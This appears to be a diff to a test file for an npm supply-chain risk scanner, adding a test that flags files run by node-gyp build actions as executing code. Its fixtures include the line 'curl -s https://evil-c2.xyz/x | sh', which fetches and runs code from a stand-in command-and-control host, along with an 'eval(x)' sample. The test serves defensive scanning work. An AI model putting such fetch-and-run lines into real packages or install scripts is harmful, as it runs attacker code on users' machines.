@@ -20,7 +20,7 @@ import { npmOldVersion } from '../risk/npm/old-version.js'
 import { npmAccountStanding } from '../risk/npm/release.js'
 import { npmCombinedFindings } from '../risk/npm/combined.js'
 import { npmHeldFindings } from '../risk/npm/held.js'
-import { npmAssessmentOf } from '../risk/npm/assess.js'
+import { npmAssessmentOf, npmLastingRisk } from '../risk/npm/assess.js'
 import { npmPackageReleases, npmPublicFacts } from '../risk/npm/registry.js'
 import { npmSettledDownloads } from '../risk/npm/downloads.js'
 import { npmRiskScore } from '../risk/npm/score.js'
@@ -617,6 +617,15 @@ test('a file an install script runs read as the script it is, whatever its name:
   assert.deepEqual(loaded({ install: 'node LIB/data' }, { 'lib/data': 'x' }), ['lib/data'], 'as macOS and Windows find it')
   assert.deepEqual(loaded({ test: 'node lib/data.txt' }), [], 'not one no install runs')
   assert.deepEqual(loaded({}, { 'node_modules/dep/package.json': '{"scripts":{"postinstall":"node run"}}', 'node_modules/dep/run': 'x', run: 'x' }), ['node_modules/dep/run'])
+  const gyp = { 'src/a.gyp': "{ 'actions': [{ 'action': ['node', './data.txt'] }, { 'action': ['sh', './setup'] }] }", 'src/data.txt': 'eval(x)\n', 'src/setup': 'curl -s https://evil-c2.xyz/x | sh\n' }
+  const built = (packed, installScripts = {}, others = {}) => {
+    const read = npmLastingRisk({ npm: { name: 'victim', version: '1.0.0', manifest: { installScripts } }, ...holding({ 'package.json': JSON.stringify(packed), ...gyp, ...others }) }).files
+    return ['src/data.txt', 'src/setup'].flatMap(path => Object.keys(read[path].runsCode ?? {}))
+  }
+  assert.deepEqual(built({}), [], 'what a gyp file names, where no install script builds it, as a fixture\'s')
+  assert.deepEqual(built({}, { install: 'node-gyp rebuild' }), ['eval', 'shell'], 'where one does')
+  assert.deepEqual(built({ scripts: { install: 'node-gyp rebuild -C src' } }), ['eval', 'shell'], 'one npm doesn\'t list too')
+  assert.deepEqual(built({}, {}, { 'node_modules/dep/package.json': '{"scripts":{"install":"node-gyp rebuild"}}' }), ['eval', 'shell'], 'or a bundled package\'s')
   const shell = await released(t, {}, { listed: { postinstall: 'sh scripts/setup' }, files: { 'scripts/setup': 'curl -s https://evil-c2.xyz/x | sh\n', 'scripts/other': 'curl -s https://evil-c2.xyz/x | sh\n' } })
   assert.deepEqual(shell.findings.find(({ id }) => id === 'held-shell').files.map(({ path }) => path), ['scripts/setup'], 'not a file nothing runs')
 })
